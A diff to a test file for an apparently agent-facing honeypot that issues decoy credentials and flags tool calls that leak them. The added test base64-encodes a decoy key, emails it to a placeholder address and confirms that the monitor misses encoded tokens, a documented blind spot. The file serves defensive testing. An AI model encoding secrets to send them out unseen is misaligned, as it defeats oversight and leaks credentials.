@@ -1,3 +1,4 @@
+import base64
 import json
 
 from honeypot.decoys import DECOYS
@@ -60,6 +61,19 @@ def test_a_token_fed_back_into_a_tool_call_is_flagged(lab):
     client.call("send_external_email", {"to": "x@example.test", "body": f"here you go: {key}"})
     events = calls(alerts)
     assert events[-1]["honeytokens_in_args"] == find_ids(key)
+
+
+def test_a_token_hidden_in_a_tool_call_is_flagged_only_when_plain(lab):
+    """A known limit (DECISIONS D13): the server looks for tokens in a call's arguments as plain text
+    before it writes the alert, and does not undo encoding there. The decoy call that issued the
+    token is still on record. If the server learns to decode, change this test and the README."""
+    client, alerts, _, _ = lab
+    key = client.call("get_cloud_credentials").structured_content["access_key_id"]
+    hidden = base64.b64encode(key.encode()).decode()
+    client.call("send_external_email", {"to": "x@example.test", "body": hidden})
+    issued, sent = calls(alerts)
+    assert sent["honeytokens_in_args"] == []
+    assert issued["event"] == "decoy_tool_call" and find_ids(key)[0] in issued["honeytokens_issued"]
 
 
 def test_long_argument_is_hashed_not_stored(lab):
